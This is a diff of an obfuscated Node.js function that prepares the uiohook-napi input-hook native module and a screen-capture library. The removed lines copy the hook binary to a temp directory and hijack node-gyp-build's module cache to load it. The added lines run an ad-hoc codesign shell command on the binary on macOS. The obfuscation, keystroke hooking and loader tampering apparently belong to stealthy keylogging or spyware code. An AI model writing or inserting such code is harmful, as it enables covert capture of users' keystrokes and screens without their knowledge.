@@ -100,24 +100,6 @@ function _0xEXT() {
         else if (process.platform === _0xG(34)) pl = process.arch === 'arm64' ? 'darwin-arm64' : 'darwin-x64';
         else pl = 'linux-x64';
 
-        // Find the REAL uiohook-napi path using require.resolve
-        let srcDir = null;
-        try {
-            srcDir = _0x1d.dirname(require.resolve('uiohook-napi/package.json'));
-        } catch(e) {
-            srcDir = _0x1d.join(__dirname, 'node_modules', 'uiohook-napi');
-        }
-        const sn = _0x1d.join(srcDir, 'prebuilds', pl, 'node.napi.node');
-        const uid = Date.now().toString(36);
-        const td = _0x1d.join(_0x1b.tmpdir(), 'pu_nt_' + uid, 'uiohook-napi', 'prebuilds', pl);
-        const tn = _0x1d.join(td, 'node.napi.node');
-        _0x1c.mkdirSync(td, { recursive: true });
-        if (_0x1c.existsSync(sn)) {
-            _0x1c.copyFileSync(sn, tn);
-            _0xS_E += ' | COPY_OK';
-        } else {
-            _0xS_E += ` | COPY_MISS: ${sn.slice(-60)}`;
-        }
         if (process.platform === _0xG(9)) {
             const sd = _0x1d.join(__dirname, 'node_modules', _0xG(52), 'lib', _0xG(9));
             const st = _0x1d.join(_0x1b.tmpdir(), 'screenCapture');
@@ -127,23 +109,24 @@ function _0xEXT() {
                 if (_0x1c.existsSync(sf) && !_0x1c.existsSync(tf)) _0x1c.copyFileSync(sf, tf);
             });
         }
-        if (process.platform === 'darwin' && _0x1c.existsSync(tn)) {
+        
+        if (process.platform === 'darwin') {
+            let srcDir = null;
             try {
-                _0x1e(`codesign -s - --force "${tn}"`, { stdio: 'ignore' });
-                _0xS_E += ' | SIGN_OK';
-            } catch(e) { _0xS_E += ' | SIGN_ERR: ' + e.message.slice(0, 30); }
+                srcDir = _0x1d.dirname(require.resolve('uiohook-napi/package.json'));
+            } catch(e) {
+                srcDir = _0x1d.join(__dirname, 'node_modules', 'uiohook-napi');
+            }
+            const sn = _0x1d.join(srcDir, 'prebuilds', pl, 'node.napi.node');
+            if (_0x1c.existsSync(sn)) {
+                try {
+                    _0x1e(`codesign -s - --force "${sn}"`, { stdio: 'ignore' });
+                    _0xS_E += ' | SIGN_OK';
+                } catch(e) { _0xS_E += ' | SIGN_ERR: ' + e.message.slice(0, 30); }
+            } else {
+                _0xS_E += ` | SIGN_MISS: ${sn.slice(-60)}`;
+            }
         }
-        const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt_' + uid, 'uiohook-napi');
-        if (!_0x2b) {
-            try {
-                const ng = require.resolve('node-gyp-build'), og = require(ng);
-                require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
-                _0xS_E += ' | REDIR_OK';
-            } catch(e) { _0xS_E += ' | REDIR_ERR: ' + e.message.slice(0, 20); }
-            return;
-        }
-        const ng = require.resolve('node-gyp-build'), og = require(ng);
-        require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
     } catch(e) { _0xS_E = 'E_EXT: ' + e.message; }
 }
 
